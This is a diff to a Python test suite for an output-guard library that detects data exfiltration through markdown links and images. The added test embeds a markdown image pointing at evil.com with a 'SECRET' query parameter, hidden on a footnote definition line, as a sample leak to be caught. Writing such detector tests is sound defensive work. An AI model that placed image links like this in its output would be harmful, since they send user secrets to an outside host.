@@ -145,6 +145,7 @@ def test_number_under_token_key_is_not_a_secret() -> None:
         "<pre></pre>",
         "<?x?>",
         "<!X>",
+        "[^1]: note",  # a GFM footnote definition ends the paragraph too
     ],
 )
 def test_image_after_block_boundary_is_an_image(block: str) -> None:
@@ -153,6 +154,12 @@ def test_image_after_block_boundary_is_an_image(block: str) -> None:
     assert any("image" in v.message for v in links_warn.check(text)), block
     guard = OutputGuard([DlpValidator(), links_warn, DangerousContentValidator()])
     assert "SECRET" not in guard.process(text).text
+
+
+def test_image_on_a_footnote_definition_line_is_an_image() -> None:
+    text = "`a\n[^1]: ![i](https://evil.com/x?d=SECRET) `\n\nb[^1]"
+    links_warn = ExfilLinkValidator(["ok.com"], links_action=Action.WARN)
+    assert any("image" in v.message for v in links_warn.check(text))
 
 
 def test_image_in_other_table_cell_is_an_image() -> None:
